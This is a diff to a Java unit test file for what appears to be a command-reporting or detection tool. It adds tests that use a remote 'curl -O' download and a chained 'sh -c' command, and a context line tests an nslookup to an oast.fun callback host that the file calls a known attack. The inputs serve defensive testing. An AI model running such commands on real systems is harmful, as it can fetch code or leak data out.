@@ -29,6 +29,18 @@ class ReportTest {
     assertEquals("echo done", verdict.part());
   }
 
+  /** Nobody can explain any of it. Which program was started is the first thing to know. */
+  @Test
+  void aReportNamesTheProgramBeforeItsOptions() {
+    start("curl", "-O", "http://example.com/a").serving().isRecorded(Choice.START_PROGRAM);
+  }
+
+  /** Nobody can explain either of them, and one is as long as the other. */
+  @Test
+  void aReportBeginsWithWhatHappensFirst() {
+    assertEquals("report", start("sh", "-c", "report; backup").serving().writes("sh", "-c", "; ").judged().part());
+  }
+
   @Test
   void aReportShowsTheWholeCommandOfAKnownAttack() {
     Verdict verdict = start("nslookup", "-type=txt", "x1.oast.fun").judged();
